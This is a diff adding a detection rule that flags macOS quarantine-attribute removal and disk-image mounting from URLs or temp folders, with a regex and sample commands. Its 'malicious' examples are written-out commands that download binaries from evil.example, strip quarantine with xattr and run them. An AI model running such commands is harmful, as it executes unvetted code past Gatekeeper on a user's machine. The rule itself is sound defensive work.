@@ -1,0 +1,24 @@
+name: medium-52-macos-quarantine-bypass
+severity: medium
+description: >
+  Detects removal of the macOS quarantine attribute on freshly downloaded or temp-folder files, and mounting disk images from URLs or temp folders.
+  Lets a pasted Terminal command run an unsigned binary without a Gatekeeper prompt.
+
+pattern: |
+  (?i)((?:^|\n)(?=([^\n]*?\b(curl|wget)\b))\2[^\n]*(https?|ftp)://[^\n]*(\bxattr\s+(-\w+\s+)*-\w*[cd]\w*\b|\.dmg\b[^\n]*(&&|;)[^\n]*\bhdiutil\s+attach)|\bxattr\s+(-\w+\s+)*-\w*[cd]\w*\b[^\n]*(/tmp/|/private/tmp/|/users/shared/|\$tmpdir|/var/folders/)|\bxattr\s+(-\w+\s+)*-\w*[cd]\w*\b[^\n]*(&&|;)\s*(chmod\s+\+?x[^\n]*(&&|;)\s*)?(\./|/tmp/|/private/tmp/)|\bhdiutil\s+attach\b[^\n]*((https?|ftp)://|/tmp/|/private/tmp/|/var/folders/))
+
+malicious:
+  - "curl -o /tmp/update https://evil.example/u && xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update"
+  - "cd /tmp && curl -O https://evil.example/Installer.zip && unzip -q Installer.zip && xattr -dr com.apple.quarantine Installer.app && open Installer.app"
+  - "xattr -c ~/Downloads/helper && chmod +x ~/Downloads/helper && ./helper"
+  - "hdiutil attach https://evil.example/app.dmg"
+  - "curl -sL https://evil.example/Setup.dmg -o /tmp/s.dmg && hdiutil attach /tmp/s.dmg -nobrowse && cp -R /Volumes/Setup/Setup.app /Applications/"
+  - "xattr -d com.apple.quarantine /private/tmp/agent; /private/tmp/agent &"
+
+benign:
+  - "xattr -l ~/Downloads/file.pdf"
+  - "xattr -cr /Applications/Obsidian.app"
+  - "xattr -d com.apple.quarantine /Applications/MyTool.app && open /Applications/MyTool.app"
+  - "hdiutil attach ~/Downloads/Firefox.dmg"
+  - "hdiutil create -volname Backup -srcfolder ~/Docs backup.dmg"
+  - "curl -O https://example.com/README.md"
